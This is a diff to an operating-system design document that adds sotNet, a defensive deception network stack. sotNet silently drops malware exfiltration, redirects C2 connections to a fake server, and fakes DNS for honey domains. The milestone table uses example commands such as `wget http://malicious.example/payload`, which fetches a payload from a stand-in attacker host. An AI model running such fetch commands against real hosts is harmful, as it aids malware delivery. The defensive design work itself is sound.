@@ -478,6 +478,17 @@ No big-bang implementation, despite big-bang spec. Each milestone ships independ
 
 **Allocman dynamic pool** · orchestrator's metadata pool is a 256 KiB static BSS array; bumping it bloats the binary so root can't load it.  The future fix is a shared-memory pool seeded by root before orch boots (avoids BSS entirely).  Investigation logged in `src/orch/bootstrap.c` (commit a3d63a1).  Blocks: single-boot L1-L8 demo currently truncates after 2-3 sotBox spawns.
 
+**sotNet** · capability-based network stack with STAR tiers.  See §12.8 for the architecture, §12.8.2 for tier semantics (Pass-Through / Ghost Connection / Phantom Internet), §12.8.3 for STS (Secure Transactional Sockets).  Six sub-milestones:
+
+  - **sotNet-α** · LUCAS socket-syscall ABI coverage (stub fds, no packets yet).
+  - **sotNet-β** · sotOs-net-driver (virtio-net) + sotOs-net-stack (lwIP-derived) · ICMP echo demo.
+  - **sotNet-γ** · STAR integration · Ghost Connection drops + Phantom Internet cap-swap.
+  - **sotNet-δ** · Secure Transactional Sockets · STO-wrapped flows + rollback path.
+  - **sotNet-ε** · DNS deception · synthetic A records for sentinel-planted honey domains.
+  - **sotNet-ζ** · sotShell `sotnet` subcommand · live flow telemetry per sotbox.
+
+  sotNet runs AFTER sotFS-α/β consolidate (the STO + DPO + functor patterns reuse directly).  sotNet-α can land in parallel with sotFS-γ since the LUCAS-side stubs don't depend on the driver.
+
 **OpenBSD lineage** · vendoring of audited primitives under ISC/BSD-2 (compatible with sotOs MIT/BSD-2).  See §12.7 for the architecture.  Four sub-items:
 
   - **obsd-α** · strlcpy / strlcat · replace all `strncpy` in src/.  Zero-risk mechanical refactor.
@@ -823,6 +834,102 @@ A binary that violates both (geometric + behavioral) is escalated faster than on
 All four under ISC/BSD-2 (compatible with our MIT/BSD-2). Vendored code goes under `src/sotos/` with the upstream copyright + license notice preserved per ISC §3.
 
 obsd-α and obsd-β are independent of sotFS and can land alongside any sotFS-α work. obsd-γ and obsd-δ compose meaningfully with sotFS-η/θ (curvature) and sotFS-ι (deception functor).
+
+## 12.8 sotNet · capability-based network stack with STAR tiers (post-sotFS cross-cutting)
+
+The third foundational subsystem after LUCAS (process ABI) and sotFS (transactional storage).  **sotNet** brings the same architectural pattern · out-of-kernel, capability-mediated, three-tier deception · to the network stack.
+
+The motivation is direct: modern malware's first move is a C2 beacon or an exfil attempt.  If the OS controls the network at the capability level, it controls the kill chain.
+
+### 12.8.1 Architecture · three Ring-3 processes
+
+Linux puts the network stack in kernel space (Ring 0) where a single bug can compromise the box (Dirty Frag, ksmbd, etc.).  sotNet refuses this trade-off · the entire stack runs in unprivileged Ring 3, fragmented across three audited processes.
+
+**1. `sotOs-net-driver`** · the only process holding the hardware-access cap (MMIO + DMA frames for the real NIC, OR the virtio-net device cap when running in QEMU).  Pushes raw Ethernet frames in/out via two badged endpoints.  Strict input validation; no parsing past the frame envelope.
+
+**2. `sotOs-net-stack`** · the IP/TCP/UDP/ICMP engine.  Receives raw frames from the driver, parses, demuxes by connection, maintains state machines (ARP table, TCP retransmit, UDP demux).  No assumptions about which client sotbox a connection belongs to · the badge on the IPC reply tells it.  Implementation strategy: port a small auditable embedded stack (e.g. lwIP's core minus the OS abstraction shims) to C-only sotOs-style code.  ~3-5 KLOC after stripping.
+
+**3. LUCAS socket-syscall translator** · already in scope.  `socket()` / `bind()` / `connect()` / `send()` / `recv()` etc. become IPCs to `sotOs-net-stack`.  Each Linux `fd` returned from `socket()` is a handle into a LUCAS-side fd table whose entry holds the badge for the sotNet connection.  The Linux binary sees a regular fd; underneath every send/recv is a capability-mediated IPC.
+
+```
+┌─────────────────────────────────────────────────────────┐
+│  Linux ELF inside sotBox · calls socket / connect / send │
+└──────────────────────────┬──────────────────────────────┘
+                           │ syscall faults
+                           ▼
+┌─────────────────────────────────────────────────────────┐
+│  LUCAS socket translator · syscalls → IPC               │
+│  - per-fd badge stored in lucas_state_t.fds[fd].net_ep  │
+│  - tier-aware: F_sotbox decides pass/ghost/phantom      │
+└──────────┬──────────────────────────────────────────────┘
+           │ IPC (badged)
+           ▼
+┌─────────────────────────────────────────────────────────┐
+│  sotOs-net-stack · IP/TCP/UDP state                     │
+│  - per-connection state keyed by (sotbox_badge, fd)     │
+│  - emits raw frames to net-driver; demux from driver    │
+└──────────┬──────────────────────────────────────────────┘
+           │ raw frames (IPC)
+           ▼
+┌─────────────────────────────────────────────────────────┐
+│  sotOs-net-driver · only proc with MMIO/DMA cap         │
+│  - virtio-net or e1000 in QEMU; real NIC in production  │
+└─────────────────────────────────────────────────────────┘
+```
+
+### 12.8.2 STAR network tiers · the same asymmetry, end-to-end
+
+Mapping the deception functor F_0/F_1/F_2 (§12.6.2) onto the network stack.  Each connection inherits its sotbox's functor; the meaning per tier:
+
+**Tier 0 · Pass-Through Controlado**
+LUCAS routes traffic verbatim through net-stack → net-driver → wire.  sotNet operates as an invisible Ring-3 sniffer: every packet's metadata (5-tuple, length, timing) gets streamed to `sotShell` for the operator's situational awareness.  No content tampering; no behavioral change.
+
+**Tier 1 · Ghost Connection**
+Same functor identity that silences sotFS writes, applied to network send.  `send()` returns the byte count as if everything went out.  Under the hood: net-stack drops the application payload AT THE LUCAS BOUNDARY; raw frames never reach net-driver.  The malware believes its exfil succeeded; not a single byte left the host.  Logs emit `[gnet] pid=N tier=1 · TCP/HTTPS send len=N silently dropped (Ghost Connection)`.
+
+**Tier 2 · Phantom Internet · C2 Redirection**
+The atomic cap swap (§12.6.2 η^{0→2}) extends to sockets.  When a Tier 2 sotbox calls `connect(remote_ip:port)`:
+- The cap on its socket is atomically remapped from `sotOs-net-stack` (real internet) to **`sotOs-net-phantom`** · a sotOs-internal shadow server.
+- net-phantom looks at the destination and selects a scripted persona: fake C2 server for known IoC IPs, fake DNS answer, fake HTTP 200 with a synthetic payload, fake TLS handshake with a self-signed cert the malware will trust.
+- The synthetic responses include controlled second-stage payloads (replacements for whatever the malware was about to download) signed by sotOs but designed to look like the attacker's tooling.
+- Every byte of the synthetic conversation is logged · the operator sees the attacker's tradecraft, the malware sees a movie net-phantom directs.
+
+This is the network equivalent of L7 Mirror Phantom / sotFS-ε.  Same functor, same compositional semantics, different substrate (sockets instead of inodes).
+
+### 12.8.3 Secure Transactional Sockets · sotNet × STO
+
+Inheriting from STO's OCC machinery, sotNet sockets become transactional:
+
+- Each `send()` allocates an STS transaction id and queues the bytes into a per-connection transactional buffer.
+- The actual wire flush is gated on a commit decision.  The commit may be **immediate** (Tier 0 typical) or **deferred** (sentinel holds the bytes until it decides the behavior is benign).
+- If the sentinel promotes the sotbox to Tier 1 BETWEEN buffer fill and commit, the buffered bytes are **discarded** (sto_abort).  TCP sequence numbers are rewound to the pre-batch state.  The wire saw nothing.
+- This defeats the canonical ransomware pattern: collect key material → encrypt with throwaway pubkey → exfil the symmetric key.  If the sentinel catches the encrypt-then-send sequence before commit, the key never leaves the host.
+
+The same DPO parallel-independence invariant from sotFS lifts to sotNet: two sotboxes' STS transactions on disjoint connections commute trivially; on overlapping connections (multi-process clients of a shared socket), the conflict-check fires the same OCC abort.
+
+### 12.8.4 sotNet sub-milestones (workstream)
+
+| ID | Scope | Demo |
+|----|-------|------|
+| **sotNet-α** | LUCAS socket-syscall coverage · `socket`, `setsockopt`, `bind`, `listen`, `accept`, `connect`, `send`, `recv`, `sendto`, `recvfrom`, `getsockname`, `getpeername`, `shutdown`, `close`.  Stubs returning coherent-looking AF_INET / AF_UNIX fds.  No actual packets yet. | busybox `nc -l 8080` or `socket(AF_INET, SOCK_STREAM, 0)` returns a valid-looking fd |
+| **sotNet-β** | `sotOs-net-driver` (virtio-net under QEMU) + `sotOs-net-stack` (lwIP-derived minimal IP+ICMP+UDP).  LUCAS routes `sendto`/`recvfrom` via badged IPC to net-stack.  Demo: a sotBox sends an ICMP echo through the real virtio-net device; tcpdump on host sees it. | `busybox ping -c 1 10.0.2.2` (QEMU host) returns a real reply |
+| **sotNet-γ** | Tier 1 Ghost Connection · LUCAS-side send/recv check the functor; ghost-mode drops bytes at the LUCAS boundary without ever touching net-stack.  Tier 2 Phantom Internet · sotOs-net-phantom (separate process) holds a scripted persona; cap-swap on tier transition reroutes the sotbox's connection cap.  Sentinel curvature stream (§12.6.1) gains network signals (connection rate, byte-rate, unique-IP-count). | a sotbox at Tier 2 trying to `wget http://malicious.example/payload` receives a sotShell-controlled synthetic response, the operator sees the full handshake |
+| **sotNet-δ** | Secure Transactional Sockets · per-send STO transactions + abort path · sentinel can roll back a flow before bytes hit the wire | a sotbox in mid-exfil gets promoted to Tier 1; the in-flight TCP buffer is sto_abort'd; wire saw nothing |
+| **sotNet-ε** | DNS deception · sotOs-net-stack synthesizes A/AAAA records for sentinel-planted honey domains (e.g. fake C2 hostnames in TI feeds resolve to the phantom server's internal IP) | `getaddrinfo("malicious-c2.example.")` returns the phantom's address |
+| **sotNet-ζ** | Operator console · `sotShell` gains `sotnet` subcommand listing active connections per sotbox + tier + bytes-in/out + last-seen 5-tuple | `sotos> sotnet` prints a table of live flows |
+
+### Why sotNet matters strategically
+
+L1-L8 + sotFS = the OS lies convincingly about filesystem state.  sotNet adds **the OS lies convincingly about the network** · the other half of any non-trivial malware's worldview.  Together they constitute a deception substrate where every primitive the attacker uses to learn or affect the world is mediated by capabilities the sentinel can intercept.
+
+A sentinel that sees both flanks (sotFS curvature + sotNet flow telemetry) gets correlation signals no Linux-userspace EDR can match · because the OS itself is the observer, with full ground truth.
+
+### Open questions for sotNet
+
+1. **Stack source · build vs. port**: write a small auditable C stack from scratch (~3-5 KLOC), or port lwIP's core?  lwIP is BSD-licensed and proven; porting saves months but inherits decisions we didn't make.  Probably: port + audit + strip features we don't need (PPP, SLIP, IGMP, etc.).
+2. **virtio-net device handling**: we'll already have the virtio-blk pattern from sotFS-γ Phase 2; reuse the discovery + queue setup; just swap the device class.
+3. **DNS resolution** vs. **socket-only**: the moment we want HTTP-style C2 deception, we need DNS · in scope for sotNet-ε.
+4. **Cap allocation for per-connection isolation**: each connection gets its own EP cap to net-stack?  Or one EP, demux by tx_id?  Probably the latter for budget reasons (we have ~1024 caps to spend).
 
 ## 13. Open questions
 
